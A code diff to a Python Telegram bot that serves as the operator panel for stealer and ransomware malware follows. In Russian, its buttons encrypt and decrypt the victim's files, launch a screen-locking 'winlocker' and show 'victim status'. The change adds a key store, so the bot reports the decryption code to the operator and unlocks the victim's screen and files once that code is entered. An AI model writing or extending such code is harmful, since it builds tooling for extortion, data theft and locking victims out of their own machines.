@@ -3,10 +3,11 @@ import asyncio
 from aiogram import Bot, Dispatcher, types
 from aiogram.filters import Command
 from aiogram.types import ReplyKeyboardMarkup, KeyboardButton
-from config import BOT_TOKEN, ADMIN_ID, LOCKER_CODE
+from config import BOT_TOKEN, ADMIN_ID
 import collector
 import encryption
 import sender
+import key_store
 
 bot = Bot(token=BOT_TOKEN)
 dp = Dispatcher()
@@ -23,6 +24,7 @@ MAIN_KB = ReplyKeyboardMarkup(
         [KeyboardButton(text="🔒 Зашифровать ФАЙЛЫ")],
         [KeyboardButton(text="🔓 Расшифровать ФАЙЛЫ")],
         [KeyboardButton(text="💀 Винлокер")],
+        [KeyboardButton(text="🔑 Пароль")],
     ],
     resize_keyboard=True,
     one_time_keyboard=False,
@@ -38,7 +40,11 @@ def is_admin(msg: types.Message) -> bool:
 async def cmd_start(msg: types.Message):
     if not is_admin(msg):
         return
-    await msg.answer("stealer online. кнопки внизу.", reply_markup=MAIN_KB)
+    code = key_store.get_code()
+    await msg.answer(
+        f"stealer online. код дешифровки: {code}",
+        reply_markup=MAIN_KB
+    )
 
 
 @dp.message(lambda m: m.text == "📊 Статус жертвы")
@@ -134,12 +140,21 @@ async def btn_winlocker(msg: types.Message):
     collector.start_winlocker()
 
 
+@dp.message(lambda m: m.text == "🔑 Пароль")
+async def btn_password(msg: types.Message):
+    if not is_admin(msg):
+        return
+    await msg.answer("напиши код доступа:", reply_markup=MAIN_KB)
+
+
 @dp.message()
 async def text_handler(msg: types.Message):
     if not is_admin(msg):
         return
     t = (msg.text or "").strip()
-    if t == LOCKER_CODE:
+    if t == key_store.get_code():
+        import winlocker
+        winlocker.unlock()
         n = collector.unlock_files()
         await msg.answer(f"код принят. расшифровано: {n}", reply_markup=MAIN_KB)
         return
